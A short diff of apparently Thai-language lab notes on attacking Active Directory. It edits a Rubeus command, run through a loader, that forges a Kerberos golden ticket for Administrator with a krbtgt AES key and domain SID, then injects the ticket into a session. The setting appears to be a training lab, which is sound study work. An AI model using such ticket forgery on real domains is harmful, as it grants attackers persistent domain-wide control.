@@ -27,7 +27,7 @@ Rubeus.exe golden /user:Administrator /domain:corp.local /sid:S-1-5-21-xxxxxxxxx
 
 อันนี้ดีกว่า
 ```powershell
-C:\AD\Tools\Loader.exe -path C:\AD\Tools\Rubeus.exe -args golden /aes256:6366243a657a4ea04e406f1abc27f1ada358ccd0138ec5ca2835067719dc7011 /sid:S-1-5-21-719815819-3726368948-3917688648 /ldap /user:Administrator /domain:dollarcorp.moneycorp.local /dc:dcorp-dc.dollarcorp.moneycorp.local /createnetonly:C:\Windows\System32\cmd.exe /show /ptt
+C:\AD\Tools\Loader.exe -path C:\AD\Tools\Rubeus.exe -args golden /aes256:6366243a657a4ea04e406f1abc27f1ada358ccd0138ec5ca2835067719dc7011 /sid:S-1-5-21-719815819-3726368948-3917688648 /user:Administrator /domain:dollarcorp.moneycorp.local /dc:dcorp-dc.dollarcorp.moneycorp.local /createnetonly:C:\Windows\System32\cmd.exe /show /ptt
 ```
 
 **นำตั๋วไปใช้**
